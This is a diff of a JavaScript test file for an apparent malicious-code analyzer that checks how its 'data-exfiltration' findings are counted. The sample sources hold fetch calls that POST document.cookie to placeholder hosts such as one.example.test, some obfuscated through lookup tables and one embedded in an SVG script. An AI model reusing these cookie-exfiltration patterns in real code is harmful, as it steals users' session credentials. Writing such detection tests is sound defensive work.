@@ -2642,7 +2642,7 @@ test('decoded layers contribute indicators from their original and rewritten cod
 });
 
 test('unflattening adds newly revealed exfiltration evidence without repeating a visible call', () => {
-  const visible = `fetch('https://one.example.test/report', { body: document.cookie })`;
+  const visible = `fetch('https://one.example.test/report', { method: 'POST', body: document.cookie })`;
   const source = `${visible};
     const table = { abcde: function(f, u, p) { return f(u, p); }, fghij: 'POST' };
     table.abcde(fetch, 'https://two.example.test/report', { method: table.fghij, body: document.cookie + suffix });`;
@@ -2660,9 +2660,9 @@ test('unflattening adds newly revealed exfiltration evidence without repeating a
 
 test('identical exfiltration calls revealed at different sites remain separate occurrences', () => {
   const source = `const table = { abcde: function(f, u, p) { return f(u, p); } };
-    table.abcde(fetch, 'https://one.example.test/report', { body: document.cookie });
-    table.abcde(fetch, 'https://one.example.test/report', { body: document.cookie });
-    fetch('https://one.example.test/report', { body: document.cookie });`;
+    table.abcde(fetch, 'https://one.example.test/report', { method: 'POST', body: document.cookie });
+    table.abcde(fetch, 'https://one.example.test/report', { method: 'POST', body: document.cookie });
+    fetch('https://one.example.test/report', { method: 'POST', body: document.cookie });`;
   const report = analyze(source);
   const { occurrences } = report.findings.find(({ id }) => id === 'data-exfiltration').evidence;
   assert.equal(occurrences.length, 3);
@@ -2672,8 +2672,8 @@ test('identical exfiltration calls revealed at different sites remain separate o
 });
 
 test('a destination resolved during unflattening updates the original exfiltration occurrence', () => {
-  const visible = `fetch(table.abcde('https://one.example.test', '/report'), { body: document.cookie })`;
-  const body = `fetch('https://one.example.test/report', { body: table.abcde(document.cookie, suffix) })`;
+  const visible = `fetch(table.abcde('https://one.example.test', '/report'), { method: 'POST', body: document.cookie })`;
+  const body = `fetch('https://one.example.test/report', { method: 'POST', body: table.abcde(document.cookie, suffix) })`;
   for (const [call, statement] of [[visible, visible], [visible, `table.fghij(tap, ${visible})`], [body, `table.fghij(tap, ${body})`]]) {
     const source = `const table = { abcde: function(a, b) { return a + b; }, fghij: function(f, v) { return f(v); } };
       ${statement};`;
@@ -2688,7 +2688,7 @@ test('alternate SVG script readings do not repeat exfiltration revealed by unfla
   const source = `<svg><script>
     const label = "&amp;";
     const table = { abcde: function(f, u, p) { return f(u, p); } };
-    table.abcde(fetch, 'https://one.example.test/report', { body: document.cookie });
+    table.abcde(fetch, 'https://one.example.test/report', { method: 'POST', body: document.cookie });
   </script></svg>`;
   const { occurrences } = analyze(source).findings.find(({ id }) => id === 'data-exfiltration').evidence;
   assert.equal(occurrences.length, 1);
@@ -2698,7 +2698,7 @@ test('alternate SVG script readings do not repeat exfiltration revealed by unfla
 
 test('rewriting a wrapper does not double its calls to the same destination', () => {
   const url = 'https://one.example.test/report';
-  const calls = ['first', 'second'].map((suffix) => `fetch('${url}', { body: table.fghij(document.cookie, ${suffix}) })`);
+  const calls = ['first', 'second'].map((suffix) => `fetch('${url}', { method: 'POST', body: table.fghij(document.cookie, ${suffix}) })`);
   const source = `const table = { abcde: function(f, v) { return f(v); }, fghij: function(a, b) { return a + b; } };
     table.abcde(tap, [${calls.join(', ')}]);`;
   const { occurrences } = analyze(source).findings.find(({ id }) => id === 'data-exfiltration').evidence;
